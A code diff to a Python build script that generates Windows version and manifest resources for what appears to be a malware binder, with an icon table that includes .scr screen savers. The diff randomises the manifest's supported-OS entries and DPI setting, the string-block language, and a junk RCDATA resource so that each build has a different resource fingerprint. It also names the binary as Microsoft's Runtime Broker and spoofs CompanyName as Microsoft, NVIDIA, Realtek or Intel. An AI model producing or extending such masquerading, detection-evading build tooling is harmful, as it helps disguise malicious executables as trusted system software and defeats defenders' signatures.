@@ -31,7 +31,20 @@ BINDER_TYPES = {
     "scr":  {"desc": "Screen Saver", "icon": "shell32_doc.ico"},
 }
 
-MANIFEST = """<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+SUPPORTED_OS = [
+    "{e2011457-1546-43c5-a5fe-008deee3d3f0}",  # Vista
+    "{35138b9a-5d96-4fbd-8e2d-a2440225f93a}",  # 7
+    "{4a2f28e3-53b9-4441-ba9c-d69d4a4a6e38}",  # 8
+    "{1f676c76-80e1-4239-95bb-83d0f6d0da78}",  # 8.1
+    "{8e0f7a12-bfb3-4fe8-b9a5-48fd50a15a9a}",  # 10/11
+]
+
+def manifest_text(rng):
+    """Per-build manifest: a stable manifest is a stable resource fingerprint."""
+    dpi = rng.choice(["true/pm", "true", "per monitor"])
+    os_lines = "".join(
+        '    <supportedOS Id="%s"/>\n' % g for g in rng.sample(SUPPORTED_OS, rng.randrange(2, 6)))
+    return """<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
 <assembly xmlns="urn:schemas-microsoft-com:asm.v1" manifestVersion="1.0">
   <assemblyIdentity type="win32" name="Microsoft.Windows.RuntimeBroker" version="10.0.26052.7379" processorArchitecture="amd64"/>
   <description>Runtime Broker</description>
@@ -42,9 +55,13 @@ MANIFEST = """<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
       </requestedPrivileges>
     </security>
   </trustInfo>
+  <compatibility xmlns="urn:schemas-microsoft-com:compatibility.v1">
+    <application>
+""" + os_lines + """    </application>
+  </compatibility>
   <application xmlns="urn:schemas-microsoft-com:asm.v3">
     <windowsSettings>
-      <dpiAware xmlns="http://schemas.microsoft.com/SMI/2005/WindowsSettings">true/pm</dpiAware>
+      <dpiAware xmlns="http://schemas.microsoft.com/SMI/2005/WindowsSettings">""" + dpi + """</dpiAware>
     </windowsSettings>
   </application>
 </assembly>
@@ -74,6 +91,18 @@ def main():
            rng.randrange(100, 999))
     ver_tuple = ",".join(str(v) for v in ver)
 
+    # Random string-block language (the Translation entry below must agree).
+    lang_id, lang_cp = rng.choice([(0x409, 1200), (0x407, 1252), (0x40c, 1252),
+                                   (0x411, 932), (0x40e, 1250)])
+    lang_block = "%04x%04x" % (lang_id, 0x04b0)
+
+    # Junk RT_RCDATA resource: random bytes at a random id, so the resource
+    # directory shape differs every build.
+    junk = rng.randbytes(rng.randrange(256, 4096))
+    with open(os.path.join(BUILD, "junk.bin"), "wb") as jf:
+        jf.write(junk)
+    junk_id = rng.randrange(2, 200)
+
     rc = """#include <winver.h>
 
 1 VERSIONINFO
@@ -87,7 +116,7 @@ FILESUBTYPE     VFT2_UNKNOWN
 BEGIN
     BLOCK "StringFileInfo"
     BEGIN
-        BLOCK "040904b0"
+        BLOCK "__LANGBLOCK__"
         BEGIN
             VALUE "CompanyName",      "__COMPANY__"
             VALUE "FileDescription",  "__DESC__"
@@ -99,10 +128,11 @@ BEGIN
     END
     BLOCK "VarFileInfo"
     BEGIN
-        VALUE "Translation", 0x409, 1200
+        VALUE "Translation", 0x__LANGID__, __LANGCP__
     END
 END
 __ICON_LINE__
+__JUNK_LINE__
 CREATEPROCESS_MANIFEST_RESOURCE_ID RT_MANIFEST "runtimebroker.manifest"
 """
     rc = (rc.replace("__VER__", ver_tuple)
@@ -112,12 +142,16 @@ CREATEPROCESS_MANIFEST_RESOURCE_ID RT_MANIFEST "runtimebroker.manifest"
             .replace("__ICON_LINE__", icon_line)
             .replace("__COMPANY__", rng.choice(
                 ["Microsoft Corporation", "Microsoft Corporation", "NVIDIA Corporation",
-                 "Realtek Semiconductor Corp.", "Intel Corporation"])))
+                 "Realtek Semiconductor Corp.", "Intel Corporation"]))
+            .replace("__LANGBLOCK__", lang_block)
+            .replace("__LANGID__", "%04x" % lang_id)
+            .replace("__LANGCP__", str(lang_cp))
+            .replace("__JUNK_LINE__", '%d RCDATA "junk.bin"\n' % junk_id))
 
     with open(os.path.join(BUILD, "version_generated.rc"), "w", newline="\n") as f:
         f.write(rc)
     with open(os.path.join(BUILD, "runtimebroker.manifest"), "w", newline="\n") as f:
-        f.write(MANIFEST)
+        f.write(manifest_text(rng))
     print(f"[+] resources generated in build/ (type={args.type or 'chain'})")
 
 
